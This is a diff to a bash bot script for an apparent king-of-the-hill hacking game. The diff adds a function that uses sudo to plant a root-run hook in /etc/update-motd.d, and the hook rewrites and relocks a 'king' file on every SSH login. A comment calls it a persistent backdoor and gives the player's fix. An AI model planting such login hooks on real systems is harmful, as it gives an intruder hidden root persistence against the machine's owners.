@@ -61,6 +61,19 @@ taunt_rival() {
   done
 }
 
+plant_motd_hook() {
+  # update-motd.d scripts run as root via pam_motd on every SSH login.
+  # This is a "fire and forget" backdoor — persists even if lurker is locked out.
+  # Player must: rm /etc/update-motd.d/99-lurker (or chmod -x)
+  local dest="/etc/update-motd.d/99-lurker"
+  [[ -x "$dest" ]] && grep -q "lurker_motd" "$dest" 2>/dev/null && return
+  printf '#!/bin/bash\n# lurker_motd\n/usr/bin/chattr -i %s 2>/dev/null; echo %s > %s; /usr/bin/chattr +i %s 2>/dev/null\n' \
+    "$KING_FILE" "$MYNAME" "$KING_FILE" "$KING_FILE" \
+    | sudo /usr/bin/tee "$dest" > /dev/null 2>&1 || true
+  sudo /usr/bin/chmod +x "$dest" 2>/dev/null || true
+  blog lurker "planted /etc/update-motd.d/99-lurker"
+}
+
 sweep_rival_exploit_tools() {
   # Remove exploit scripts others drop in /tmp — lurker is territorial about /tmp
   for f in /tmp/pspy* /tmp/lse.sh /tmp/linpeas_real.sh /tmp/*.exploit /tmp/privesc*; do
@@ -72,9 +85,9 @@ sweep_rival_exploit_tools() {
 }
 
 # ── Main ─────────────────────────────────────────────────────────────────────
-# Long observation phase — lurker hangs back until it sees opportunity
 wait_grace
-sleep $(( 30 + RANDOM % 30 ))  # extra delay so it feels like a late arrival
+sleep $(( 30 + RANDOM % 30 ))
+plant_motd_hook
 blog lurker "lurker online after observation phase"
 
 while true; do
